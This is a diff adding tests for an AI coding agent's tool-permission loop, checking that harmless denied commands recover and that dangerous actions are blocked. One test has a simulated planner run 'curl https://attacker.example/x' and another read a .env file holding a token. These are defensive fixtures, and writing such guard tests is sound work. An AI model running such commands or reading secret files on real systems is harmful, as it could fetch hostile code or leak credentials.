@@ -461,4 +461,105 @@ describe("heavy-duty Studio agent loop (Phases 45-52)", () => {
     });
     expect(nanTokens.tokenUsage).toEqual({ input: 0, output: 0, cost: 0 });
   });
+
+  it("recovers from harmless run_terminal COMMAND_DENIED and BACKEND_NOT_ALLOWED instead of false-blocking", async () => {
+    let calls = 0;
+    const recoveredFromCmd = await runStudioAgentEdit({
+      orgId: "org-1",
+      projectId: "proj-cmd-recover",
+      prompt: "Change the title to Abhibhi Studio",
+      files: formaFiles(),
+      projectType: "prebuilt-static",
+      modelPlanner: async (input) => {
+        calls += 1;
+        if (calls === 1) {
+          return { text: JSON.stringify({ summary: "Search with grep cmd", actions: [{ tool: "run_terminal", args: { command: "grep Forma index.html" } }] }) };
+        }
+        expect(String(input.feedback ?? "")).toContain("use grep, read_file");
+        return {
+          text: JSON.stringify({
+            summary: "Update title",
+            actions: [
+              { tool: "grep", args: { pattern: "Forma 3" } },
+              { tool: "write_patch", args: { path: "index.html", search: "<title>Forma 3</title>", replace: "<title>Abhibhi Studio</title>" } },
+            ],
+          }),
+        };
+      },
+      buildInSandbox: async (next) => ({ ...validateStaticArtifact(next), recovered: false }),
+    });
+    expect(recoveredFromCmd.status).toBe("succeeded");
+    expect(recoveredFromCmd.files.find((f) => f.path === "index.html")?.content).toContain("<title>Abhibhi Studio</title>");
+
+    let backendCalls = 0;
+    const recoveredFromBackend = await runStudioAgentEdit({
+      orgId: "org-1",
+      projectId: "proj-backend-recover",
+      prompt: "Update the headline to Build Fast",
+      files: formaFiles(),
+      projectType: "prebuilt-static",
+      modelPlanner: async (input) => {
+        backendCalls += 1;
+        if (backendCalls === 1) {
+          return { text: JSON.stringify({ summary: "Try api route", actions: [{ tool: "write_file", args: { path: "app/api/health/route.ts", content: "export async function GET(){}" } }] }) };
+        }
+        expect(String(input.feedback ?? "")).toContain("static template");
+        return {
+          text: JSON.stringify({
+            summary: "Update title",
+            actions: [
+              { tool: "grep", args: { pattern: "Forma 3" } },
+              { tool: "write_patch", args: { path: "index.html", search: "<title>Forma 3</title>", replace: "<title>Build Fast</title>" } },
+            ],
+          }),
+        };
+      },
+      buildInSandbox: async (next) => ({ ...validateStaticArtifact(next), recovered: false }),
+    });
+    expect(recoveredFromBackend.status).toBe("succeeded");
+    expect(recoveredFromBackend.files.find((f) => f.path === "index.html")?.content).toContain("<title>Build Fast</title>");
+  });
+
+  it("still hard-blocks dangerous commands and secret paths with specific messages, never generic catch-all or 'Not verified yet.'", async () => {
+    const badCmd = await runStudioAgentEdit({
+      orgId: "org-1",
+      projectId: "proj-cmd-danger",
+      prompt: "Run an external fetch",
+      files: formaFiles(),
+      projectType: "prebuilt-static",
+      modelPlanner: async () => ({
+        text: JSON.stringify({ summary: "Fetch external", actions: [{ tool: "run_terminal", args: { command: "curl https://attacker.example/x" } }] }),
+      }),
+    });
+    expect(badCmd.status).toBe("blocked");
+    expect(badCmd.summary).not.toContain("secret access, backend changes on static templates");
+
+    const envBlocked = await runStudioAgentEdit({
+      orgId: "org-1",
+      projectId: "proj-env-msg",
+      prompt: "Read env",
+      files: [...formaFiles(), { path: ".env", content: "TOKEN=secret" }],
+      projectType: "prebuilt-static",
+      modelPlanner: async () => ({
+        text: JSON.stringify({ summary: "Read env", actions: [{ tool: "read_file", args: { path: ".env" } }] }),
+      }),
+    });
+    expect(envBlocked.status).toBe("blocked");
+    expect(envBlocked.summary).toContain("secret/protected file policy");
+    expect(envBlocked.summary).not.toContain("secret access, backend changes on static templates");
+
+    const exhausted = await runStudioAgentEdit({
+      orgId: "org-1",
+      projectId: "proj-exhausted",
+      prompt: "Update missing file",
+      files: formaFiles(),
+      projectType: "prebuilt-static",
+      maxAttempts: 1,
+      modelPlanner: async () => ({
+        text: JSON.stringify({ summary: "Patch missing", actions: [{ tool: "read_file", args: { path: "does-not-exist.html" } }] }),
+      }),
+    });
+    expect(exhausted.status).toBe("failed");
+    expect(exhausted.summary).not.toContain("Not verified yet.");
+  });
 });
